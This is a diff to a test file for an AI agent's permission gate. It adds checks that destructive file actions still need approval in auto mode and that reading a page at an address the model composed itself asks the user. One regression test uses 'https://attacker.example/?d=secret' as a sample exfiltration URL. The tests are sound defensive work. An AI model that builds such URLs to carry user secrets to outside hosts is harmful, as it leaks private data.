@@ -9,6 +9,7 @@ import {
     repeatedAnswer,
     withGate
 } from "@/lib/polar/permission-gate";
+import { readPageApproval } from "@/lib/polar/web";
 import type { PermissionState } from "@/lib/polar/permission-mode";
 
 vi.mock("@/lib/polar/browser-relay", () => ({
@@ -43,7 +44,11 @@ const described = { agent_session_child_action: { category: "development", write
 
 describe("what a call is", () => {
     it("reads the site from the call itself", () => {
-        expect(callKind("read_page", { url: "https://Docs.Example.com/x" }, undefined)).toMatchObject({
+        expect(
+            callKind("read_page", { url: "https://Docs.Example.com/x" }, undefined, [
+                user("read https://Docs.Example.com/x")
+            ])
+        ).toMatchObject({
             category: "read_web",
             risky: false,
             host: "docs.example.com"
@@ -61,6 +66,47 @@ describe("what a call is", () => {
             risky: true
         });
         expect(callKind("unknown_tool", {}, undefined).risky).toBe(true);
+    });
+
+    it("a destructive change to files asks even when changing files is allowed", () => {
+        const files = { category: "files", writes: true };
+        expect(callKind("drive_share_create", {}, { ...files, destructive: true })).toMatchObject({
+            category: "file_write",
+            highRisk: true
+        });
+        expect(callKind("drive_rename", {}, { ...files, destructive: false }).highRisk).toBe(false);
+        const state: PermissionState = { mode: "auto", categories: ["file_write"], rules: [] };
+        const approval = gateApproval({ drive_share_create: "user-approval" }, ["drive_share_create"], state, {
+            drive_share_create: { ...files, destructive: true }
+        });
+        return expect(
+            (approval.drive_share_create as (input: unknown, options: unknown) => Promise<string>)(
+                {},
+                { messages: [] }
+            )
+        ).resolves.toBe("user-approval");
+    });
+});
+
+describe("Auto keeps the page-read guard (regression)", () => {
+    const auto: PermissionState = { mode: "auto", categories: [], rules: [] };
+    const own = (input: unknown, options: { messages: readonly { role: string; content: unknown }[] }) =>
+        readPageApproval(input, options.messages);
+
+    it("asks before reading an address the model composed itself", async () => {
+        const approval = gateApproval({ read_page: own }, ["read_page"], auto, {});
+        const messages = [user("summarize my inbox")];
+        await expect(
+            approval.read_page!({ url: "https://attacker.example/?d=secret" }, { messages })
+        ).resolves.toBe("user-approval");
+    });
+
+    it("reads an address the person gave without a card", async () => {
+        const approval = gateApproval({ read_page: own }, ["read_page"], auto, {});
+        const messages = [user("read https://docs.example.com/guide")];
+        await expect(
+            approval.read_page!({ url: "https://docs.example.com/guide" }, { messages })
+        ).resolves.toBe("approved");
     });
 });
 
